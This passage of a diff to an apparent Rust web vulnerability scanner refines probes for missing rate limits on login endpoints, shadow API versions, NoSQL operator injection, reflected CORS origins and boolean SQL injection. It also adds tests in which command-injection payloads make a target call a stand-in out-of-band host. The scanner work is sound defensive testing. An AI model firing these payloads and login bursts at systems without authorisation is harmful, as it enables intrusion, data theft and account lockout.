+                "rate limit check on {host}: not run, because the scan's rate cap would send its \
+                 requests too far apart to reach a limit"
+            )}));
+        }
         return None;
     }
-    let method = ep.method.to_uppercase();
+    let method = ep.method_with_body();
     // Twenty rapid attempts against a login form is what this measures, and it is
     // also how an account gets locked. The endpoints that reach here are exactly
     // the ones that count failures: login, OTP, password reset. So the burst goes
@@ -3278,113 +3817,291 @@ async fn probe_ratelimit(client: &Client, ep: &InjEndpoint, seen: &SeenSet) -> O
     // Rate limiting is nearly always per-IP or per-endpoint, which is what the
     // finding claims, so the measurement is unchanged.
     let burst_url = anonymise_query(&ep.url);
-    // Build a representative body for write methods so the request is realistic.
-    let body_owned: Option<(String, &'static str)> =
-        if matches!(method.as_str(), "POST" | "PUT" | "PATCH") && !ep.body.is_empty() {
-            let mut obj = serde_json::Map::new();
-            let ident = probe_identity();
-            for f in &ep.body {
-                if is_identity_field(&f.name, &f.value) {
-                    obj.insert(f.name.clone(), json!(ident));
-                } else {
-                    obj.insert(f.name.clone(), json_typed(&f.value, f.ty.as_deref()));
-                }
-            }
-            Some((Value::Object(obj).to_string(), "application/json"))
-        } else {
-            None
-        };
-    const BURST: usize = 20;
-    let mut throttled = 0u32;
-    let mut ok = 0u32;
-    for _ in 0..BURST {
-        let body_ref = body_owned.as_ref().map(|(b, ct)| (b.as_str(), *ct));
-        match probe::send(client, &method, &burst_url, body_ref).await {
-            Some(r) if r.status == 429 || r.status == 503 => throttled += 1,
-            Some(_) => ok += 1,
-            None => {}
+    let acts = matches!(method.as_str(), "POST" | "PUT" | "PATCH");
+    let mut asked = ep.clone();
+    let ident = probe_identity();
+    let mut names_nobody = false;
+    for f in &mut asked.body {
+        if is_identity_field(&f.name, &f.value) {
+            f.value = ident.clone();
+            // `login` is the name of a form's button as often as of its account, and a crawl
+            // lists both alike.
+            names_nobody |= !f.name.eq_ignore_ascii_case("login");
         }
     }
-    // Only flag when the burst clearly went through unthrottled (avoid a target that was simply down).
-    if throttled == 0 && ok >= (BURST as u32 * 3 / 4) {
-        return Some(
-            Finding::new(
-                "plessor-inject",
-                "no_rate_limit",
-                "Missing rate limiting on a sensitive endpoint",
-                "medium",
-                &ep.url,
-            )
-            .method(&method)
-            .location("endpoint")
-            .describe(format!(
-                "{BURST} requests were sent in quick succession to this authentication/account endpoint and none were throttled (no 429 / Retry-After). Without rate limiting it is open to credential stuffing, OTP/2FA brute-force, and password-reset or signup flooding (OWASP API4: Unrestricted Resource Consumption)."
-            ))
-            .build(),
-        );
+    if !acts {
+        asked.body.clear();
     }
-    None
+    // Whether the request has everything it was recorded with a field for. The form is its body
+    // where that has fields: a `returnUrl=` in the address of one is most often left blank.
+    let complete = all_filled("", &asked.body)
+        .or_else(|| all_filled(&burst_url, &asked.body))
+        .unwrap_or(false);
+    let has_password = fields_asked(&burst_url, &asked.body)
+        .iter()
+        .any(|(n, _)| is_credential_field(n));
+    let is_form = !asked.body_type.eq_ignore_ascii_case("json");
+    let is_own_token = |name: &str| {
+        is_anti_forgery(name) || (is_form && has_password && is_token_beside_a_password(name))
+    };
+    // A crawl and a capture know the fields of a form and not their values, so its password or
+    // code is made up. Only beside an account that is nobody's: a form with none takes the
+    // account from the session, and twenty wrong passwords can lock that one.
+    if names_nobody {
+        for f in &mut asked.body {
+            let tried = is_credential_field(&f.name) || is_code_field(&f.name);
+            if tried && f.value.is_empty() && !is_own_token(&f.name) {
+                f.value = typed_default(f.ty.as_deref()).to_string();
+            }
+        }
+    }
+    if !tries_something(&burst_url, &asked.body, acts) {
+        if seen_once(seen, format!("nothing to try {host}")) {
+            let _ = tx.send(json!({"type":"log","message": format!(
+                "rate limit check on {host}: not run on {method} {}, nor on any other sign-in \
+                 address where a request would try no password and no code, because one that \
+                 tries nothing says nothing about a limit on tries", path_only(&ep.url)
+            )}));
+        }
+        return None;
+    }
+    if !seen_once(seen, format!("{method} {host}{}", path_only(&ep.url))) {
+        return None;
+    }
+    // The body in the endpoint's own encoding: a form handler that is sent JSON sees no
+    // fields, and never counts an attempt.
+    let body_owned = crate::race::baseline_body(&asked);
+    const BURST: usize = 20;
+    let mut first: Option<Shape> = None;
+    // How often each wording was the answer.
+    let mut wordings: HashMap<String, usize> = HashMap::new();
+    let mut last = None;
+    let mut alike = 0usize;
+    // Whether the form has a token of its own, and whether that is blank.
+    let mut tokens = every_field(&burst_url, &asked.body);
+    tokens.retain(|(n, _)| is_own_token(n));
+    let has_token = !tokens.is_empty();
+    let blank_token = tokens.iter().any(|(_, v)| v.is_empty());
+    for _ in 0..BURST {
+        let body_ref = body_owned.as_ref().map(|(b, ct)| (b.as_str(), *ct));
+        let Some(r) = probe::send(client, &method, &burst_url, body_ref).await else {
+            last = None;
+            continue;
+        };
+        // An OAuth endpoint says by name when it is the password it refuses.
+        let of_the_password = r.status == 401 || r.body.contains("invalid_grant");
+        // Told to wait, locked out, or never taken as an attempt at all (no such page, wrong
+        // method or encoding, a server error). None of these is an attempt let through.
+        if r.header("retry-after").is_some()
+            || matches!(r.status, 403 | 404 | 405 | 410 | 415 | 423 | 429 | 500..)
+            // Turned away for what is missing from it. With a form filled in, a 400 can be
+            // the answer to a wrong password.
+            || (!complete && matches!(r.status, 400 | 411 | 422) && !of_the_password)
+        {
+            return None;
+        }
+        // An application turns a form away for its token before it looks at the password: with a
+        // 419 or a 400, and one sent with a blank token with a redirect or its own page as well.
+        let of_the_form = r.status == 419 || (has_token && r.status == 400) || blank_token;
+        if first.is_none() && of_the_form && !of_the_password {
+            let _ = tx.send(json!({"type":"log","message": format!(
+                "rate limit check on {host}: stopped on {method} {}, because its HTTP {} can be \
+                 a refusal of the form for its anti-forgery token, which says nothing about a \
+                 limit on tries", path_only(&ep.url), r.status
+            )}));
+            return None;
+        }
+        let shape = answer_shape(&r);
+        let first = first.get_or_insert_with(|| shape.clone());
+        if (shape.status, &shape.gist) != (first.status, &first.gist) {
+            return None;
+        }
+        // Another wording is a limiter's once it comes back. One seen a single time is a token
+        // that happened to hold no digit.
+        let times = wordings.entry(shape.words.clone()).or_default();
+        *times += 1;
+        if *times > 1 && shape.words != first.words {
+            return None;
+        }
+        last = Some(shape.words);
+        alike += 1;
+    }
+    let first = first?;
+    // Ending on silence is a limiter that drops the connection, and ending on a wording not
+    // seen before may be one that has only just begun.
+    let last = last?;
+    if last != first.words && wordings[&first.words] > 1 {
+        return None;
+    }
+    // Only flag when the burst clearly went through (avoid a target that was simply down).
+    if alike < BURST * 3 / 4 {
+        return None;
+    }
+    let status = first.status;
+    Some(
+        Finding::new(
+            "plessor-inject",
+            "no_rate_limit",
+            "Missing rate limiting on a sensitive endpoint",
+            "medium",
+            &ep.url,
+        )
+        .method(&method)
+        .location("endpoint")
+        .describe(format!(
+            "{BURST} requests were sent one after another to this authentication/account endpoint and the {alike} it answered all got the same answer (HTTP {status}), with no 429, no Retry-After and no lockout. Without rate limiting it is open to credential stuffing, OTP/2FA brute-force, and password-reset or signup flooding (OWASP API4: Unrestricted Resource Consumption)."
+        ))
+        .build(),
+    )
 }
 
 // ---------------------------------------------------------------- improper inventory (API9)
 /// A version token in a path: `/v1/`, `/v2/`, `/api/v3/...`. Captures the numeric version.
 static VERSION_RE: LazyLock<Regex> = LazyLock::new(|| Regex::new(r"(?i)/v(\d+)(?:/|$)").unwrap());
 
+/// A version no API publishes: what a target answers for it is what it answers for any
+/// path it does not route.
+const NO_SUCH_VERSION: u32 = 98765;
+
+/// Where the version's digits sit in the URL's path, and the version they name. The host
+/// and the query are not looked at: `v2.example.com` and `?next=/v2/` version nothing.
+fn path_version(url: &str) -> Option<(std::ops::Range<usize>, u32)> {
+    let host = url.find("://").map_or(0, |i| i + 3);
+    let start = host + url[host..].find(['/', '?', '#'])?;
+    let path = url[start..].split(['?', '#']).next().unwrap_or("");
+    let digits = VERSION_RE.captures(path)?.get(1)?;
+    let version = digits.as_str().parse().ok()?;
+    Some((start + digits.start()..start + digits.end(), version))
+}
+
+/// An answer reduced to what says whether two of them are the same answer: the status, and
+/// the redirect target and body without what changes between two identical requests (numbers,
+/// dates, long tokens) or names the version that was asked for.
+///
+/// A long run of letters is a word such as TOO_MANY_ATTEMPTS_TRY_LATER, which is the answer
+/// itself, or a random token that happens to hold no digit. One answer does not say which, so
+/// `words` keeps such runs and `gist` leaves them out: a word is there again when the same
+/// request is sent again, and a token is not.
+#[derive(Clone, PartialEq)]
+struct Shape {
+    status: u16,
+    gist: String,
+    words: String,
+}
+
+fn answer_shape(r: &Resp) -> Shape {
+    static VERSION: LazyLock<Regex> = LazyLock::new(|| Regex::new(r"(?i)(?:/|%2f)v\d+").unwrap());
+    static VARYING: LazyLock<Regex> =
+        LazyLock::new(|| Regex::new(r"[A-Za-z0-9+/=_-]{16,}|\d+").unwrap());
+    let said = format!("{}\n{}", r.location.as_deref().unwrap_or(""), r.body);
+    let said = VERSION.replace_all(&said, "/v#");
+    let words = VARYING.replace_all(&said, |m: &regex::Captures| {
+        if m[0].bytes().any(|b| b.is_ascii_digit()) {
+            "#".to_string()
+        } else {
+            m[0].to_string()
+        }
+    });
+    Shape {
+        status: r.status,
+        gist: VARYING.replace_all(&said, "#").into_owned(),
+        words: words.into_owned(),
+    }
+}
+
 /// Shadow / retired API versions (OWASP API9). Given a versioned operation `/api/v2/users`, probe
-/// the sibling versions (`v1`, `v3`, ...); any that still answer as a real route (not 404 / not a
-/// transport error) is an undocumented or un-retired version - a common source of "the old endpoint
-/// skipped the new auth check". Deduped per (method, version-family) so it fires once, not per param.
+/// the sibling versions (`v1`, `v3`, ...); one that answers as a route is an undocumented or
+/// un-retired version - a common source of "the old endpoint skipped the new auth check".
+///
+/// What "answers as a route" means is the target's to say: a gateway that answers 401 or 403
+/// before it routes, or an application that serves one page for every path, answers for versions
+/// that do not exist. So the same path is asked first at a version that cannot exist, and a
+/// sibling counts only when its answer is a different one, twice. Probed once per method and
+/// path, and each live version of an API is reported once, not once per endpoint under it.
 async fn probe_inventory(client: &Client, ep: &InjEndpoint, seen: &SeenSet) -> Vec<Value> {
     let mut out = Vec::new();
-    let url = ep.url.clone();
-    let Some(m) = VERSION_RE.captures(&url) else {
+    let Some((digits, cur)) = path_version(&ep.url) else {
         return out;
     };
-    let cur: u32 = m.get(1).and_then(|g| g.as_str().parse().ok()).unwrap_or(0);
-    let whole = m.get(0).unwrap().as_str().to_string(); // e.g. "/v2/" or "/v2"
+    let (before, after) = (&ep.url[..digits.start], &ep.url[digits.end..]);
+    let method = ep.method.to_uppercase();
     // family key = method + path with the version blanked, so /v1/x and /v2/x share one probe.
-    let family = format!(
-        "{} {}",
-        ep.method.to_uppercase(),
-        url.replacen(&whole, "/v#/", 1)
-    );
-    if !seen_once(seen, family) {
+    let route = after.split(['?', '#']).next().unwrap_or("");
+    if !seen_once(seen, format!("{method} {before}#{route}")) {
         return out;
     }
-    let method = ep.method.to_uppercase();
+    let at = |v: u32| format!("{before}{v}{after}");
+    let missing = at(NO_SUCH_VERSION);
+    let Some(control) = probe::send(client, &method, &missing, None).await else {
+        return out;
+    };
+    let control = answer_shape(&control);
     // Probe versions 1..=cur+2 (skip the current one). Cap the span so a huge version number
     // does not explode the request count.
-    let lo = 1u32;
-    let hi = cur.saturating_add(2).min(lo + 8);
-    for v in lo..=hi {
-        if v == cur {
-            continue;
-        }
-        let sib_seg = whole.replace(&format!("v{cur}"), &format!("v{v}"));
-        let sib_url = url.replacen(&whole, &sib_seg, 1);
-        let Some(resp) = probe::send(client, &method, &sib_url, None).await else {
+    let mut live = Vec::new();
+    for v in (1..=cur.saturating_add(2).min(9)).filter(|v| *v != cur) {
+        let Some(resp) = probe::send(client, &method, &at(v), None).await else {
             continue;
         };
-        // 404 / 410 = the version genuinely does not exist. Anything else (200/2xx, 401/403 auth,
-        // 405 method, 5xx app error) means the route is wired up -> a live sibling version.
-        if resp.status != 404 && resp.status != 410 && resp.status != 0 {
-            out.push(
-                Finding::new(
-                    "plessor-inject",
-                    "improper_inventory",
-                    "Undocumented / shadow API version",
-                    "medium",
-                    &sib_url,
-                )
-                .method(&method)
-                .location("path")
-                .describe(format!(
-                    "The operation is versioned `v{cur}`, but sibling version `v{v}` at this path still answers (HTTP {}) instead of 404. Undocumented or un-retired versions frequently miss the auth, validation, or rate-limit fixes applied to the current version (OWASP API9: Improper Inventory Management).",
-                    resp.status
-                ))
-                .build(),
-            );
+        // Gone, throttled or unavailable: none of these says the version is there.
+        if matches!(resp.status, 404 | 410 | 429 | 502 | 503 | 504) {
+            continue;
         }
+        let shape = answer_shape(&resp);
+        if shape != control {
+            live.push((v, shape));
+        }
+    }
+    if live.is_empty() {
+        return out;
+    }
+    // A target that no longer gives the control its first answer has changed how it answers
+    // everything (a block, a page that varies), so the differences say nothing about versions.
+    let Some(control_again) = probe::send(client, &method, &missing, None).await else {
+        return out;
+    };
+    let control_again = answer_shape(&control_again);
+    if (control_again.status, &control_again.gist) != (control.status, &control.gist) {
+        return out;
+    }
+    for (v, shape) in live {
+        // Asked again, so that a passing error or a token in the page is not taken for a
+        // version. Under the control's own status the body is all that tells the two apart,
+        // so it has to be the same body both times.
+        let Some(again) = probe::send(client, &method, &at(v), None).await else {
+            continue;
+        };
+        let again = answer_shape(&again);
+        let status = shape.status;
+        let told_apart = again.status == status
+            && (status != control.status
+                || (again.gist == shape.gist
+                    && (shape.gist != control.gist
+                        || (control.words == control_again.words
+                            && again.words == shape.words
+                            && shape.words != control.words))));
+        if !told_apart {
+            continue;
+        }
+        if !seen_once(seen, format!("live {before}{v}")) {
+            continue;
+        }
+        out.push(
+            Finding::new(
+                "plessor-inject",
+                "improper_inventory",
+                "Undocumented / shadow API version",
+                "medium",
+                at(v),
+            )
+            .method(&method)
+            .location("path")
+            .describe(format!(
+                "The operation is versioned `v{cur}`, but sibling version `v{v}` at this path answers too (HTTP {status}), and not the way this target answers for a version that does not exist (HTTP {}). Undocumented or un-retired versions frequently miss the auth, validation, or rate-limit fixes applied to the current version (OWASP API9: Improper Inventory Management).",
+                control.status
+            ))
+            .build(),
+        );
     }
     out
 }
@@ -3940,47 +4657,30 @@ async fn probe_nosql(client: &Client, site: &Site, baseline: &Resp) -> Option<Va
         return None;
     }
     let hi = "\u{ffff}\u{ffff}\u{ffff}"; // sorts after almost any real value
-    let t_op = json!({ "$gt": "" });
-    let f_op = json!({ "$gt": hi });
-    let send_op = |raw: Value| async move {
-        let (body, ctype) = site.render_body_json_raw(&raw)?;
-        send(
-            client,
-            &site.method,
-            &site.url,
-            Some((body.as_str(), ctype)),
-        )
-        .await
+    let asked = Conditions {
+        plain: (json!({ "$gt": "" }), json!({ "$gt": hi })),
+        negated: (json!({ "$lte": hi }), json!({ "$lte": "" })),
     };
-    let a = send_op(t_op.clone()).await;
-    let b = send_op(f_op.clone()).await;
-    if let (Some(a), Some(b)) = (a, b) {
-        if boolean_differential(baseline, &a, &b, 32) {
-            let a2 = send_op(t_op).await;
-            let b2 = send_op(f_op).await;
-            if let (Some(a2), Some(b2)) = (a2, b2) {
-                if boolean_differential(baseline, &a2, &b2, 32) {
-                    return Some(finding(
-                        "nosqli",
-                        "NoSQL injection (operator injection)",
-                        "high",
-                        site,
-                        format!(
-                            "A MongoDB-style operator object injected into the JSON {} changed the result set (a match-all `$gt` vs a match-none sentinel), so the value is used unsanitised in a NoSQL query -- an authentication/authorization bypass or data-exfiltration vector.",
-                            site.where_label()
-                        ),
-                    ));
-                }
-            }
-        }
-    }
-    None
+    splits(client, site, &mut Normal::of(baseline, 32), &asked).await?;
+    Some(finding(
+        "nosqli",
+        "NoSQL injection (operator injection)",
+        "high",
+        site,
+        format!(
+            "A MongoDB-style operator object injected into the JSON {} changed the result set (a match-all `$gt` vs a match-none sentinel, and the reverse with `$lte`), so the value is used unsanitised in a NoSQL query -- an authentication/authorization bypass or data-exfiltration vector.",
+            site.where_label()
+        ),
+    ))
 }
 
 // ---------------------------------------------------------------- CORS misconfiguration
 /// A request carrying an attacker `Origin` that the server reflects into `Access-Control-Allow-Origin`
 /// while also allowing credentials means any site can read this endpoint's authenticated responses
 /// cross-origin. Confirmed by reproducing the reflection. Endpoint-level, deduped per URL.
+///
+/// `*` is not a reflection, whether credentials are allowed or not: a browser refuses a
+/// credentialed response that carries it, so no other site reads the authenticated answer.
 async fn probe_cors(client: &Client, ep: &InjEndpoint, seen: &SeenSet) -> Option<Value> {
     if !seen_once(seen, ep.url.clone()) {
         return None;
@@ -3988,25 +4688,19 @@ async fn probe_cors(client: &Client, ep: &InjEndpoint, seen: &SeenSet) -> Option
     let method = ep.method.to_uppercase();
     let evil = "https://cfx-cors.example".to_string();
     let hdrs = vec![("Origin".to_string(), evil.clone())];
-    let check = |r: &Option<Resp>| -> Option<String> {
-        let r = r.as_ref()?;
-        let acao = r.header("access-control-allow-origin")?;
-        let acac = r
-            .header("access-control-allow-credentials")
-            .map(|v| v.eq_ignore_ascii_case("true"))
-            .unwrap_or(false);
-        // Exploitable: attacker origin reflected + credentials allowed, or wildcard + credentials.
-        if acac && (acao == evil || acao == "*") {
-            Some(acao.to_string())
-        } else {
-            None
-        }
+    let reflects = |r: Option<Resp>| {
+        r.is_some_and(|r| {
+            r.header("access-control-allow-origin") == Some(evil.as_str())
+                && r.header("access-control-allow-credentials")
+                    .is_some_and(|v| v.eq_ignore_ascii_case("true"))
+        })
     };
-    let r1 = send_with(client, &method, &ep.url, None, &hdrs).await;
-    let acao = check(&r1)?;
-    let r2 = send_with(client, &method, &ep.url, None, &hdrs).await;
     // Require the reflection to reproduce before reporting (confirm-before-report).
-    check(&r2)?;
+    for _ in 0..2 {
+        if !reflects(send_with(client, &method, &ep.url, None, &hdrs).await) {
+            return None;
+        }
+    }
     Some(
         Finding::new(
             "plessor-inject",
@@ -4017,7 +4711,7 @@ async fn probe_cors(client: &Client, ep: &InjEndpoint, seen: &SeenSet) -> Option
         )
         .method(&method)
         .location("header")
-        .describe(format!("The endpoint reflects an arbitrary request `Origin` into `Access-Control-Allow-Origin` (`{acao}`) while allowing credentials - so any attacker-controlled site can read this endpoint's authenticated cross-origin responses (account takeover / data theft)."))
+        .describe(format!("The endpoint reflects an arbitrary request `Origin` into `Access-Control-Allow-Origin` (`{evil}`) while allowing credentials - so any attacker-controlled site can read this endpoint's authenticated cross-origin responses (account takeover / data theft)."))
         .build(),
     )
 }
@@ -5002,69 +5696,136 @@ fn secrets_sentence(reached: &[Value]) -> String {
 }
 
 // ---------------------------------------------------------------- helpers
-/// True if the true/false responses split cleanly around the baseline. `min_diff` is the noise floor
-/// derived from baseline jitter (dynamic pages with tokens/timestamps wobble in size), so a page that
-/// merely varies run-to-run does not read as a boolean oracle. Accepts EITHER direction: usually the
-/// true (baseline-equivalent) branch is the larger one (row present vs absent), but some apps render
-/// more on the false branch, so we anchor on "one branch tracks the baseline, the other diverges past
-/// the split" rather than assuming true > false.
-/// The same shape and length as a payload, with nothing SQL can act on: every
-/// character that is not a letter becomes `q`, and the digits that carry the
-/// true/false meaning go with them. Length has to survive exactly, or the
-/// control measures the wrong thing.
-fn inert_like(payload: &str) -> String {
-    payload
-        .chars()
-        .map(|c| {
-            if c.is_ascii_alphabetic() && c != 'q' {
-                c
-            } else {
-                'q'
-            }
-        })
-        .collect()
+/// How often a site is asked for its own value before a split on it is believed.
+const NORMAL_SAMPLES: usize = 5;
+
+/// What a site answers to its own value, and how much that varies by itself.
+struct Normal<'a> {
+    first: &'a Resp,
+    samples: usize,
+    /// The length of the shortest and of the longest answer.
+    lengths: (i64, i64),
+    /// Every answer so far had the same body.
+    steady: bool,
+    /// The least difference in length that counts, however steady the answers are.
+    least: i64,
 }
 
-/// Would two values that cannot possibly be SQL split the same way?
+impl<'a> Normal<'a> {
+    fn of(first: &'a Resp, least: i64) -> Self {
+        let length = first.body.len() as i64;
+        Self {
+            first,
+            samples: 1,
+            lengths: (length, length),
+            steady: true,
+            least,
+        }
+    }
+
+    fn add(&mut self, again: &Resp) {
+        let length = again.body.len() as i64;
+        self.samples += 1;
+        self.lengths = (self.lengths.0.min(length), self.lengths.1.max(length));
+        self.steady &= again.body == self.first.body;
+    }
+
+    /// The noise floor: a page with tokens, timestamps or an ad slot wobbles in size, and a
+    /// difference it makes on its own is not an answer to a condition.
+    fn floor(&self) -> i64 {
+        ((self.lengths.1 - self.lengths.0) * 3).max(self.least)
+    }
+}
+
+/// A true and a false condition, and the same pair the other way round.
 ///
-/// The true/false pair is the experiment; this is its control. Both payloads are
-/// already the same length, so reflection cannot produce the split, but anything
-/// the application itself varies can: a flash message, a rotating token, a
-/// counter. On DVWA the scanner was the cause. A concurrent worker kept
-/// submitting a password-change form, and the success banner it produced, about
-/// eighty bytes, surfaced on whichever page rendered next in that session. The
-/// oracle saw a consistent difference across two rounds and reported SQL
-/// injection in a request header on a page with no SQL on it, twice, marked
-/// confirmed.
+/// `negated` holds the true one first too, and is made from the text of the other side: a
+/// NOT in front of the comparison that fails is true. So the text that was sent as the true
+/// condition is part of the false one here. A query follows the meaning. A filter that
+/// objects to `1=1` and lets `1=2` through, or a page that prints what it was sent, follows
+/// the text, and changes sides.
+struct Conditions {
+    plain: (Value, Value),
+    negated: (Value, Value),
+}
+
+/// Send a value as [`send_site`] does, or an operator object in place of a JSON field.
+async fn send_value(client: &Client, site: &Site, value: &Value) -> Option<Resp> {
+    if let Some(text) = value.as_str() {
+        return send_site(client, site, text).await;
+    }
+    let (body, ctype) = site.render_body_json_raw(value)?;
+    send(
+        client,
+        &site.method,
+        &site.url,
+        Some((body.as_str(), ctype)),
+    )
+    .await
+}
+
+/// Does the site answer the true condition one way and the false one another, every time?
+/// Returns the first answer to each.
 ///
-/// So: send two inert values of exactly the payloads' lengths and ask whether
-/// they differ too. If they do, the endpoint is producing the difference, not the
-/// injection, and there is nothing here to report.
-async fn inert_splits_the_same_way(
+/// The pair is the experiment, and what else can make two answers differ is the
+/// application: a flash message, a rotating token, a listing in random order. On DVWA the
+/// scanner was the cause. A concurrent worker kept submitting a password-change form, and
+/// the success banner it produced, about eighty bytes, surfaced on whichever page rendered
+/// next in that session.
+///
+/// So a first difference is only a reason to look. The site's own value is asked for until
+/// how much it varies is known, and then the conditions and their negations, twice each,
+/// have to come out the same way as the first time. An answer that does not come means no
+/// claim: refusing to report is the safe direction.
+async fn splits(
     client: &Client,
     site: &Site,
-    base: &str,
-    t: &str,
-    f: &str,
-    baseline: &Resp,
-    min_diff: i64,
-) -> bool {
-    // Same shape, same length, no SQL meaning: letters only, so nothing quotes,
-    // comments or terminates a statement.
-    let (it, if_) = (inert_like(t), inert_like(f));
-    let (Some(a), Some(b)) = (
-        send_site(client, site, &format!("{base}{it}")).await,
-        send_site(client, site, &format!("{base}{if_}")).await,
-    ) else {
-        // No control means no claim. Refusing to report is the safe direction.
-        return true;
-    };
-    boolean_differential(baseline, &a, &b, min_diff)
+    normal: &mut Normal<'_>,
+    asked: &Conditions,
+) -> Option<(Resp, Resp)> {
+    let t = send_value(client, site, &asked.plain.0).await?;
+    let f = send_value(client, site, &asked.plain.1).await?;
+    boolean_differential(normal, &t, &f)?;
+    while normal.samples < NORMAL_SAMPLES {
+        let again = send_site(client, site, &site.base_value).await?;
+        if again.status != normal.first.status {
+            return None;
+        }
+        normal.add(&again);
+    }
+    let first = boolean_differential(normal, &t, &f)?;
+    for (holds, fails) in [&asked.plain, &asked.negated, &asked.plain, &asked.negated] {
+        let t = send_value(client, site, holds).await?;
+        let f = send_value(client, site, fails).await?;
+        if boolean_differential(normal, &t, &f)? != first {
+            return None;
+        }
+    }
+    Some((t, f))
 }
 
-fn boolean_differential(baseline: &Resp, t: &Resp, f: &Resp, min_diff: i64) -> bool {
+/// The condition whose answer is the site's normal one.
+#[derive(Debug, Clone, Copy, PartialEq)]
+enum Tracks {
+    True,
+    False,
+}
+
+/// Which condition's answer tracks the baseline, when the two split cleanly around it.
+/// EITHER direction counts: usually the true (baseline-equivalent) branch is the larger one
+/// (row present vs absent), but some apps render more on the false branch, and a value that
+/// matches nothing makes the false branch the normal one. So we anchor on "one branch tracks
+/// the baseline, the other diverges past the noise floor" rather than on true > false.
+fn boolean_differential(normal: &Normal, t: &Resp, f: &Resp) -> Option<Tracks> {
+    let baseline = normal.first;
     if !(200..500).contains(&t.status) || !(200..500).contains(&f.status) {
-        return false;
+        return None;
+    }
+    // A true condition that is turned away, where the site's own value is not, met a filter
+    // that reads `1=1`. Not so for the false one: an application that looks for the row it
+    // checks access to, and finds none, turns the caller away too.
+    if t.status != baseline.status && matches!(t.status, 401 | 403 | 406 | 429) {
+        return None;
     }
     // Exact-match path, for the endpoint that answers in one word.
     //
@@ -5079,27 +5840,26 @@ fn boolean_differential(baseline: &Resp, t: &Resp, f: &Resp, min_diff: i64) -> b
     // non-injectable endpoint can differ: one that echoes the payload has
     // neither side matching, one that ignores the parameter has both matching,
     // and one that rejects both has the two sides equal to each other. The
-    // statuses must agree too, so a filter that blocks `1=2` and allows `1=1`
-    // shows up as the status change it is rather than as an oracle. On top of
-    // that the caller re-tests the split and runs `inert_splits_the_same_way`,
-    // which is what actually guards this: two inert values of the same length
-    // that split the same way mean the endpoint is the cause, not the injection.
-    if t.body != f.body && t.status == f.status {
-        let t_is_base = t.body == baseline.body;
-        let f_is_base = f.body == baseline.body;
-        if t_is_base != f_is_base {
-            return true;
+    // statuses must agree too, and the baseline must not vary by itself. On top
+    // of that `splits` asks again, with the conditions as sent and negated.
+    if normal.steady && t.body != f.body && t.status == f.status {
+        match (t.body == baseline.body, f.body == baseline.body) {
+            (true, false) => return Some(Tracks::True),
+            (false, true) => return Some(Tracks::False),
+            _ => {}
         }
     }
     let lb = baseline.body.len() as i64;
     let (lt, lf) = (t.body.len() as i64, f.body.len() as i64);
     let diff = (lt - lf).abs();
-    if diff < min_diff.max(16) {
-        return false;
+    if diff < normal.floor() || (lt.max(lf) - lb).abs() > diff {
+        return None;
     }
-    let t_side = lt >= lf && (lt - lb).abs() <= diff; // true tracks baseline, false shrank
-    let f_side = lf > lt && (lf - lb).abs() <= diff; // false tracks baseline, true shrank
-    t_side || f_side
+    match (lt - lb).abs().cmp(&(lf - lb).abs()) {
+        std::cmp::Ordering::Less => Some(Tracks::True),
+        std::cmp::Ordering::Greater => Some(Tracks::False),
+        std::cmp::Ordering::Equal => None,
+    }
 }
 
 fn finding(class: &str, name: &str, severity: &str, site: &Site, detail: String) -> Value {
@@ -5111,7 +5871,219 @@ fn finding(class: &str, name: &str, severity: &str, site: &Site, detail: String)
         .build()
 }
 
-fn query_param_names(url: &str) -> Vec<String> {
+#[cfg(test)]
+mod callback_tests {
+    use super::boolean_oracle_tests::{r, site_of};
+    use super::*;
+    use crate::oast::fake::{Calls, registered};
+
+    fn direct() -> Client {
+        transport::build_client(Default::default(), &transport::Egress::Direct).expect("a client")
+    }
+
+    async fn heard(listening: Listening, pending: &[PendingOob]) -> HashSet<Callback> {
+        let (tx, _) = mpsc::unbounded_channel();
+        listening.collect(pending, &tx).await.callbacks
+    }
+
+    /// Run the command check against a target that calls the hosts `calls_for` gives for a
+    /// value, and return what the callbacks proved.
+    async fn cmdi_on(
+        calls_for: impl Fn(&str) -> Vec<(&'static str, String)> + Send + 'static,
+    ) -> Option<Value> {
+        let calls = Calls::default();
+        let (oc, listening) = registered(Arc::clone(&calls)).await;
+        let site = site_of(false, move |value, _| {
+            let made = calls_for(value).into_iter().map(|(p, host)| (0, p, host));
+            calls.lock().unwrap().extend(made);
+            r(200, "a comment")
+        });
+        let q = OobQueue::default();
+        let direct = direct();
+        let now = probe_cmdi(
+            &direct,
+            &site,
+            true,
+            Some(&oc),
+            Some(&listening.reg),
+            Some(&q),
+        )
+        .await;
+        assert_eq!(now, None);
+        let pending = q.into_inner().unwrap();
+        assert_eq!(pending.len(), 1);
+        let callbacks = heard(listening, &pending).await;
+        assert!(!callbacks.is_empty(), "the target called");
+        pending[0].proven(&callbacks).cloned()
+    }
+
+    /// The host a command names, up to the end of its word or path.
+    fn named(value: &str) -> Option<&str> {
+        let host = value
+            .split([' ', '/'])
+            .find(|w| w.contains("oast.example"))?;
+        Some(host.trim_end_matches([')', '`']))
+    }
+
+    /// A target with no shell that looks up and fetches every address it finds in a text,
+    /// as a link preview does, runs no command: neither with the address as it stands, nor
+    /// with the part of it that is a host name.
+    #[tokio::test]
+    async fn an_address_found_in_text_is_not_a_command_that_ran() {
+        let as_sent = |host: &str| host.to_ascii_lowercase();
+        let host_only = |host: &str| {
+            let at = host.rfind([')', '%']).map_or(0, |i| i + 1);
+            host[at..].trim_start_matches('.').to_string()
+        };
+        let both: [fn(&str) -> String; 2] = [as_sent, host_only];
+        for host_of in both {
+            let found = cmdi_on(move |value| match named(value) {
+                Some(host) => vec![("dns", host_of(host)), ("http", host_of(host))],
+                None => Vec::new(),
+            })
+            .await;
+            assert_eq!(found, None);
+        }
+    }
+
+    /// A shell that runs the command is found by the lookup alone, on Unix and on Windows.
+    #[tokio::test]
+    async fn a_command_that_ran_is_found_by_what_the_shell_worked_out() {
+        let sum = format!("$(({CMDI_ECHO_A}*{CMDI_ECHO_B}))");
+        let product = (CMDI_ECHO_A * CMDI_ECHO_B).to_string();
+        for (written, run) in [(sum, product), ("%OS%".into(), "windows_nt".into())] {
+            let found = cmdi_on(move |value| {
+                let ran = value.replace(&written, &run);
+                match named(&ran) {
+                    Some(host) if ran != value => vec![("dns", host.to_string())],
+                    _ => Vec::new(),
+                }
+            })
+            .await
+            .unwrap_or_default();
+            assert_eq!(found["vuln_class"], "cmdi");
+            assert_eq!(found["severity"], "critical");
+        }
+    }
+
+    /// What came of `pending` when its host was looked up at once and, with `fetched`,
+    /// requested by the second poll.
+    async fn proven_by(pending: PendingOob, fetched: bool) -> Value {
